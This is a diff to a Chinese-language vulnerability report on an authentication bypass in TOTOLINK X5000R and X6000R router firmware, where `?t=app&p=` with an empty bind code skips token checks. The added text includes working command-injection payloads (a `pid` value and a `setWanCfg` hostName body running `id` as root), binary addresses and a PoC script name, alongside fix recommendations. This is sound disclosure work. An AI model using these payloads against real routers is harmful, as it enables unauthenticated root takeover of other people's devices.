@@ -9,6 +9,7 @@
 | V9.1.0cu.2415_B20250515（最新） |  动态验证：得到 `uid=0(root)` |
 | V9.1.0cu.2350_B20230313 | 动态验证：得到 `uid=0(root)`；运行时有 `/userdata//product` 警告，但绕过成立 |
 | V9.1.0cu.2089_B20211224（对照） | 动态验证：请求均返回 `token invalid`，不受影响 |
+| X6000R V9.4.0cu.652_B20230116 | 动态验证：`?t=app&p=` 免 token 即可触达受保护接口；`setWanCfg` 注入得到 `uid=0(root)` |
 
 固件信息：
 
@@ -16,8 +17,9 @@
 |---|---|
 | 2415_B20250515 | `9c61cb547aa5a813d4678868a87f323aa701c1603209220600123e98fa4b6c54` |
 | 2350_B20230313 | `29206d2f24b1a9b2bdaacfaddef949046ea15b510e519d0ac765f38efbdff484` |
+| X6000R 652_B20230116 | `5b6f32abd7f9b054232d6341adef79222e20c8a1bf5a831e70cd4a15d12d1fb7` |
 
-版本信息(2415)：
+版本信息(X5000R_2415)：
 
 ![2415 版本信息](./assets/12_version.png)
 
@@ -52,6 +54,8 @@ v27 = (strcmp(p, bind) == 0);
   -> root 命令执行
 ```
 
+> **X6000R 差异**：触发参数完全相同（`?t=app&p=`），但绑定变量是 **`app_bind`**，位于 `/etc/config/system` 的 `config sys crpc`（出厂无该 option → 空串）；后端为单一 aarch64 二进制 **`/usr/sbin/shttpd`**（不是 X5000R 的 `cstecgi.cgi` + `libcscommon.so`）；被跳过的 token 存于 **`/var/cste/temp_status` 的 `session_id`**（不是 `/tmp/cookie_key`）。X6000R 上举例用的注入点是 `setWanCfg.hostName`。
+
 前提条件：
 
 1. **未配对（`AppBindCode` 为空）**：包括出厂、恢复出厂、以及从未用 App 配对过的设备。`/userdata/product` 不存在或没有 `AppBindCode`，`p=` 留空即可。
@@ -67,6 +71,8 @@ v27 = (strcmp(p, bind) == 0);
 `/userdata/product` 不存在或没有 `AppBindCode`，因此 `AppBindCode` 为空。
 
 ![未配对状态：没有 product 文件](./assets/09_no_product.png)
+
+> **X6000R 差异：X6000R 不看 `/userdata/product`，而是看 `/etc/config/system` 的 `config sys crpc` —— 出厂没有 `option app_bind`，故 `app_bind` 为空。
 
 ### 第 2 步：基线请求
 
@@ -87,6 +93,8 @@ Content-Type: application/json
 
 普通请求被 token 校验拦截。
 
+> **X6000R 差异：同样不带 `t=app`，X6000R 用 `{"topicurl":"getSyslogCfg"}`（其 `getPasswordCfg` 属免认证白名单、不能作证据），返回 `{"errcode": -1, "errmsg": "token invalid"}`。
+
 ### 第 3 步：认证绕过
 
 加上 `t=app&p=`：
@@ -105,6 +113,8 @@ Content-Type: application/json
 ```
 
 这说明请求已经跳过认证，进入功能处理。
+
+> **X6000R 差异：`POST /cgi-bin/cstecgi.cgi?t=app&p=` + `{"topicurl":"getSyslogCfg"}` → `{"enable": "0", "rtLogEnabled": "", "rtLogServer": "0"}`；`getWanCfg`/`getTr069Cfg` 等同样免认证可达。
 
 ### 第 4 步：未授权命令执行
 
@@ -128,6 +138,14 @@ kill 1;id>/tmp/PROOF 2>&1;#
 ```text
 uid=0(root) gid=0(root) groups=65534(nogroup),0(root)
 ```
+
+> **X6000R 差异**：X6000R 用 `setWanCfg` 的 `hostName`（拼进 `echo  '%s'  > /proc/sys/kernel/hostname`，格式串 `0x42f02d`）。请求体：
+>
+> ```
+> {"topicurl":"setWanCfg","hostName":"x'; id > /tmp/PWN; '","dhcpMtu":"1500","proto":1,"dnsMode":"0","ttlWay":"1","lcpEchoEnable":"1","clone":"0","cloneMac":"1C:F4:08:53:15:6D"}
+> ```
+>
+> 响应 `{"success":true,...}`；`/tmp/PWN` 内容为 `uid=0(root) gid=0(root) groups=65534(nogroup),0(root)`。
 
 ### 第 5 步：反证
 
@@ -159,11 +177,15 @@ p=BOUNDKEY -> {"admuser": ""}
 
 已配对设备需要正确的配对码；未配对状态则可用空 `p` 绕过。
 
+> **X6000R 差异**：把 `option app_bind 'MYSECRET'` 写进 `config sys crpc` 后：`p=空` → token invalid；`p=MYSECRET` → 返回配置；`p=错误值` → token invalid。
+
 ### 完整运行输出
 
 ![完整运行输出](./assets/07_dynamic.png)
 
 截图中的编号是测试脚本的内部编号；`3. 未授权命令执行` 对应本文第 4 步。
+
+> **X6000R 差异：复现脚本 `03_report/poc/repro_tapp_bypass_X6000R.sh` 在 qemu-aarch64 + `unshare -r` 真实 chroot 下跑完全部 11 项检查，退出码 0。
 
 ## 代码分析
 
@@ -195,6 +217,8 @@ else if ( strstr(v26, "t=app") != 0 )
 ```
 
 出厂设备发送 `?t=app&p=` 时，`p` 和 `AppBindCode` 都是空字符串，比较成立。
+
+> **X6000R 差异：`main` 中 `strstr(QUERY_STRING,"t=app")`（串 `0x42c270`）→ 取 `p`（`0x42e77b`）→ `Uci_Get_Str(n,"crpc","app_bind")`（`crpc` `0x42c27f`、`app_bind` `0x42c276`）→ `strcmp(p, app_bind)`；放行后在 `0x409f70` 处直接 `blr` 调 handler，跳过 `0x40b690` 的 token 校验。
 
 ### `v27` 为真时，任意功能都放行
 
@@ -254,6 +278,8 @@ return sub_4038F8("0", "reserv");
 ```
 
 请求中的 `pid="1;id>/tmp/PROOF 2>&1;#"` 会变成 `kill 1;id>/tmp/PROOF 2>&1;#`，分号后的 `id` 被执行。
+
+> **X6000R 差异：X6000R 的注入点是 `setWanCfg`（函数起点 `0x423bbc`）→ `snprintf("echo  '%s'  > /proc/sys/kernel/hostname", hostName)`（`0x42f02d`）→ 经 PLT `0x404ab0` 的 `doSystem`/`CsteSystem`（→ `system`）执行；参数无转义、无过滤。
 
 ### 分发关系：`disconnectVPN` 到 `sub_410C34`
 
@@ -360,6 +386,7 @@ config rule remote
 
 ## 与公开漏洞区别
 
+
 | CVE | 版本 / 组件 | 类型 | 认证要求 / CVSS | 与本文的区别 |
 |---|---|---|---|---|
 | **本文漏洞** | X5000R 2415/2350 / `t=app` + 空 `AppBindCode` | 认证绕过 | 无（未配对）/ 8.8（默认） | 任意 topic → root RCE；根因是认证绕过，不是单个 handler 注入 |
@@ -373,7 +400,10 @@ config rule remote
 
 其他 TOTOLINK X5000R 问题（如 CVE-2023-33485、CVE-2024-42736/42737、CVE-2021-45735）属于溢出、已认证注入或明文登录等，入口和根因均不同。
 
+
 ## 修复建议
+> **X6000R 对应**：第 1 条即"`app_bind` 为空时拒绝 `t=app`"；第 5 条即"对 `hostName` 等进入 shell 的参数做白名单/转义，优先 `execve` 参数数组"。
+
 
 1. `AppBindCode` 为空时，拒绝 `t=app` 请求，视为“未配对”。
 2. `t=app` 通道只允许 App 专用的最小 topic 白名单，不要复用管理面分发。
@@ -383,7 +413,7 @@ config rule remote
 
 ## 关键程序地址
 
-以下地址基于 2415_B20250515 的 IDA 分析，已用 IDA 核对；2350 的地址可能不同。
+以下地址基于 2415_B20250515 的 IDA 分析；
 
 | 地址 | 对象 | 说明 |
 |---|---|---|
